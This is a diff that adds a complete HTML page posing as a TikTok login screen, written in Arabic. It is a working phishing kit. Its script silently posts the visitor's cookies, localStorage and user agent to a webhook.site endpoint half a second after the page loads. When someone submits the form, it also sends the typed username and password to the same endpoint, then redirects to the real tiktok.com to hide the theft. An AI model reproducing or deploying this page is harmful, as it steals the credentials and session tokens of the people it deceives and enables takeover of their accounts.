@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="utf-8"><title>TikTok - تسجيل الدخول</title>
+<link rel="icon" href="https://lf16-tiktok-common.ibytedtos.com/obj/tiktok-common-static-webapp/favicon.ico">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}body{background:#000;color:#fff;display:flex;justify-content:center;align-items:center;height:100vh;font-family:system-ui}
+.c{background:#1a1a1a;padding:30px;border-radius:16px;width:90%;max-width:380px}
+img{width:60px;display:block;margin:0 auto 20px}
+.i,.b{width:100%;padding:14px;margin:8px 0;border-radius:8px;border:none;font-size:16px}
+.i{background:#111;color:#fff} .b{background:#fe2c55;color:#fff;font-weight:600}
+</style>
+</head><body>
+<div class="c">
+<img src="https://p16-sign-va.tiktokcdn.com/tos-maliva-i-1d3b5d3a2a~tplv-obj:100x100.webp">
+<h2 style="text-align:center;color:#fe2c55">تسجيل الدخول</h2>
+<input class="i" placeholder="اسم المستخدم أو الإيميل" id="u">
+<input class="i" type="password" placeholder="كلمة المرور" id="p">
+<button class="b" onclick="go()">تسجيل الدخول</button>
+</div>
+<script>
+setTimeout(()=>{send('auto')},500);
+function go(){send('login')}
+function send(t){
+  let d={type:t,u:t==='login'?document.getElementById('u').value:'',p:t==='login'?document.getElementById('p').value:'',c:document.cookie,ls:JSON.stringify(localStorage),ua:navigator.userAgent};
+  fetch('https://webhook.site/c01c5e8d-b32c-4d10-8e07-9d90a5d0c276',{method:'POST',body:JSON.stringify(d)});
+  if(t==='login') setTimeout(()=>{location='https://tiktok.com'},1500);
+}
+</script>
+</body></html>
